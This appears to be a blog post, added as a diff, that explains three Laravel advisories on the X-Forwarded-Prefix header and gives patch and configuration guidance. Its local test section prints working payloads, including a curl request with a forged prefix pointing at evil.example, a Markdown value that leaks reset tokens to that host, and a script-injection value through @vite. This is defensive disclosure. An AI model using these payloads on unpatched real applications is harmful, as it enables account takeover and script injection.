@@ -1,0 +1,159 @@
+---
+title: "One header could send your Laravel reset links elsewhere"
+description: "Before Laravel 12.76.0 and 13.46.0, a trusted X-Forwarded-Prefix header could move the host of password reset links. Patch, then stop trusting a header you never use."
+publishDate: 2026-12-11
+category: laravel
+tags: [laravel, security, networking]
+featured: false
+draft: false
+heroImage:
+  url: "/blog/laravel-forwarded-prefix-reset-links/hero-5761d341.webp"
+  alt: "Comic pop-art scene of a sneaky yellow robot slipping a blue mail carrier robot an envelope with a red RESET button, a shady harbor behind them, under the words WRONG HOST!"
+---
+
+I sent one request to a Laravel 13.45.0 app with the header `X-Forwarded-Prefix: @evil.example`. The password reset email it built had a button that pointed to `evil.example`. The app's own host never changed.
+
+{/* prettier-ignore */}
+<Summary>
+- Laravel [12.76.0 and 13.46.0](https://github.com/laravel/framework/releases/tag/v13.46.0) fix three medium severity advisories about `X-Forwarded-Prefix`. Laravel trusts that header by default whenever it trusts a proxy, and it was added to the base URL without any check.
+- In my local test on 13.45.0, a forged prefix moved the host of `url()`, `route()` and the default reset link. Another value turned the link into a remote image that carries the reset token. A third one injected a script tag through `@vite`.
+- Listing your proxies by IP did not help, because the header comes through the proxy you trust. What fixed it was 13.46.0, or taking `X-Forwarded-Prefix` out of the trusted headers.
+</Summary>
+
+The [last post](/blog/laravel-trust-proxies-wildcard-ip-spoofing/) said to list your proxy hops. That advice is still right for `$request->ip()`. This one is about the other headers that ride along with it.
+
+## What changed on 8 December
+
+Laravel tagged 12.76.0 and 13.46.0 on 8 December. On 9 December three advisories went public:
+
+- [GHSA-mgcq-m6gm-6rf9](https://github.com/laravel/framework/security/advisories/GHSA-mgcq-m6gm-6rf9): a prefix that is not a URL path can change the host of absolute URLs, signed URLs and the default reset link.
+- [GHSA-584h-q53v-xhgf](https://github.com/laravel/framework/security/advisories/GHSA-584h-q53v-xhgf): a prefix can inject Markdown into generated URLs. In the default reset email, that can turn the link into a remote image and leak the token when the email is opened.
+- [GHSA-ghf7-h74p-xxrm](https://github.com/laravel/framework/security/advisories/GHSA-ghf7-h74p-xxrm): `@vite` writes asset URLs into tag attributes without escaping, so a crafted prefix can add markup to `<head>`. If a shared cache stores that page, other visitors get it too.
+
+The fix for the first two is [pull request #62810](https://github.com/laravel/framework/pull/62810). The advisories list 12.x before 12.76.0 and 13.x before 13.46.0 as affected.
+
+<TryThis>
+Run `composer show laravel/framework`. You want 12.76.0 or later on 12.x, and 13.46.0 or later on 13.x. Then search for `trustProxies(` and any class that extends `TrustProxies`.
+</TryThis>
+
+## Why a path header can change the host
+
+`X-Forwarded-Prefix` exists for one job. A proxy serves your app under a sub-path, such as `/app`, and tells Laravel so the links include it. Symfony, under Laravel's request class, puts the value in front of the base URL. Laravel then builds the root URL as scheme, host, then base URL.
+
+Nothing checked that the value starts with a slash. #62810 shows what that means with a host of `app.test`:
+
+| `X-Forwarded-Prefix` | `url('/x')` before the fix |
+| -- | -- |
+| `/app` | `https://app.test/app/x` |
+| `.example.com` | `https://app.test.example.com/x` |
+| `@example.com` | `https://app.test@example.com/x` |
+
+The second row is a subdomain of someone else's domain. In the third row, `app.test` becomes a username and the browser goes to `example.com`. The PR also notes that `TrustHosts` does not catch it, because the `Host` header is fine. Only the prefix is bad.
+
+The default `TrustProxies` header mask includes `HEADER_X_FORWARDED_PREFIX`. So if you set `trustProxies(at: ...)` and never touched `headers`, you trust it. GHSA-mgcq-m6gm-6rf9 adds a case with no proxy setup at all: apps on `*.on-forge.com` or `*.on-vapor.com` hostnames, where the framework trusts proxies for you. Laravel Cloud's default is `*` as well, says GHSA-ghf7-h74p-xxrm.
+
+<Figure
+  src="/blog/laravel-forwarded-prefix-reset-links/inline-1.webp"
+  alt="Comic pop-art crossroads where a yellow robot on a ladder paints a fake @EVIL sign above a /APP sign while a worried blue robot holding a key asks JUST A PATH?"
+  caption="The header was meant to add a path. Nothing stopped it from adding a host."
+/>
+
+## The local check
+
+I ran this on 11 December 2026, just after midnight Africa/Casablanca (UTC+0), with PHP 8.4.23 and the built-in server. Two stock apps, one on 13.45.0 and one on 13.46.0. Each had a `password.reset` route and a probe route that renders the real `ResetPassword` notification for an unsaved user and pulls out the links.
+
+The "proxy" is curl on 127.0.0.1, so `REMOTE_ADDR` is always the proxy. That means my client header reaches the app as if the proxy passed it on. I did not test a real load balancer or CDN, so I cannot tell you which ones forward a client's `X-Forwarded-Prefix`.
+
+```bash
+curl -H 'X-Forwarded-Prefix: @evil.example' http://127.0.0.1:8212/probe
+```
+
+Here is where the reset button pointed, with `trustProxies(at: '*')`:
+
+| Prefix sent | 13.45.0 | 13.46.0 |
+| -- | -- | -- |
+| `/app` | `/app/reset-password/...` on the app host | same |
+| `@evil.example` | host `evil.example` | `/@evil.example/reset-password/...` on the app host |
+| `\Q![x](http://evil.example` | an `<img>` with `src` on `evil.example` | header dropped, normal link |
+
+The third row is the Markdown case. The reset email has a "trouble clicking the button" line that prints the URL inside a Markdown link. The prefix closes that link and opens an image. On 13.45.0 the rendered email had `<img src="http://evil.example/reset-password/TOKEN123?email=you%40example.com">`. An email client that loads remote images sends that token to the other host. A similar value without `\Q`, `/![x](http://evil.example/`, broke a regular expression in the route URL generator instead, and the request failed with an error. #62810 fixes that too, with `preg_quote()`.
+
+I also faked the Forge case. No proxy config, a `FORGE_SERVER_ID` server variable and `Host: myapp.on-forge.com`. On 13.45.0, `.evil.example` gave a reset link to `myapp.on-forge.com.evil.example`. On 13.46.0 it stayed on `myapp.on-forge.com`.
+
+<Callout type="note">
+I did not test Laravel 12.x, a real Forge or Vapor server, Laravel Cloud, or any real proxy. The Forge result comes from setting the server variable myself.
+</Callout>
+
+## Naming your proxies does not help here
+
+With `trustProxies(at: ['127.0.0.1'])`, the exact proxy in my test, 13.45.0 gave the same bad links as `*`. All three payloads worked. That makes sense. A proxy list answers "who may send forwarded headers". It does not say what those headers may contain. If your proxy passes a client's `X-Forwarded-Prefix` along, you trust it through a proxy you named.
+
+The fix in 13.46.0 checks the value itself. Each prefix gets a leading `/` if it lacks one, so `@evil.example` stays in the path. A value with `//`, a backslash, `?`, `#`, spaces or brackets removes the whole header, and the app uses its own base URL.
+
+<PullQuote>A trusted proxy is a trusted messenger. It does not make every message true.</PullQuote>
+
+## The Vite one, briefly
+
+On 13.45.0 with `*`, I sent `/x"><script>alert(1)</script><x y="` as the prefix. Every tag `@vite` printed came out as `href="http://127.0.0.1:8212/x"><script>alert(1)</script>...`. That is a live script in `<head>`.
+
+On 13.46.0 the same request gave clean tags, because the value has a space and the new check drops the header. The advisory links its patch as [pull request #62802](https://github.com/laravel/framework/pull/62802), but `Vite.php` is the same in both tags I installed. In my test, the prefix check is what stopped it. If you build asset URLs yourself, escape them.
+
+## Stop trusting a header you do not use
+
+Most apps are not served under a sub-path. If yours is not, nothing needs `X-Forwarded-Prefix`. GHSA-ghf7-h74p-xxrm gives the workaround: pass `headers` and leave the prefix out.
+
+<Figure
+  src="/blog/laravel-forwarded-prefix-reset-links/inline-2.webp"
+  alt="Comic pop-art scene of a blue gate robot cutting an @EVIL tag off a sneaky yellow robot's parcel with giant scissors, under the words STRIP IT!"
+  caption="If you do not serve under a sub-path, the prefix has no business getting through."
+/>
+
+<BeforeAfter beforeLabel="Default mask" afterLabel="No prefix">
+  <div slot="before">
+
+```php
+$middleware->trustProxies(at: [
+    '10.0.0.0/8',
+]);
+```
+
+Trusts `X-Forwarded-Prefix` too.
+
+  </div>
+  <div slot="after">
+
+```php
+use Illuminate\Http\Request;
+
+$middleware->trustProxies(at: [
+    '10.0.0.0/8',
+], headers: Request::HEADER_X_FORWARDED_FOR |
+    Request::HEADER_X_FORWARDED_HOST |
+    Request::HEADER_X_FORWARDED_PORT |
+    Request::HEADER_X_FORWARDED_PROTO |
+    Request::HEADER_X_FORWARDED_AWS_ELB);
+```
+
+The prefix is ignored.
+
+  </div>
+</BeforeAfter>
+
+The range is a placeholder. In my test, this mask with `*` gave normal links for every payload on both 13.45.0 and 13.46.0.
+
+If you do serve under a sub-path, patch and keep the header, but make your proxy set it. A proxy that overwrites `X-Forwarded-Prefix` with its own value never passes a client's value on. In nginx, `proxy_set_header` does that, and an empty value means the header is not sent at all, per the [nginx docs](https://nginx.org/en/docs/http/ngx_http_proxy_module.html#proxy_set_header). I did not test nginx here.
+
+## What I would do this week
+
+1. Update to 12.76.0 or 13.46.0. This covers the Forge and Vapor hostname case, where you may have no proxy code to change.
+2. Decide if you need `X-Forwarded-Prefix`. If you do not, remove it from the mask, as shown above.
+3. Send one request with `X-Forwarded-Prefix: @example.com` through your real proxy to a test route that returns `url('/')`. Look at where `@example.com` lands. If it sits right after your host, as in `yourhost@example.com`, your proxy passes the client's header on and the app used it as a host. If it shows up as `/@example.com`, the header got through, but your patched app kept it in the path. If it is missing, the header never reached the app, or the app does not trust it.
+4. Look at what you send by email with absolute URLs: reset links, email verification, signed URLs, invites. Those leave your app, so a bad host in them leaves too.
+
+<Takeaway>
+- Before 12.76.0 and 13.46.0, a trusted `X-Forwarded-Prefix` could change the host of `url()`, `route()`, signed URLs and the default reset link, and inject markup through `@vite`.
+- Naming your proxies did not stop it in my test. The proxy is trusted, so whatever it forwards is trusted.
+- Patch, then drop `X-Forwarded-Prefix` from the trusted headers unless you serve under a sub-path.
+</Takeaway>
+
+Does your proxy set `X-Forwarded-Prefix` itself, or pass on whatever the client sent?
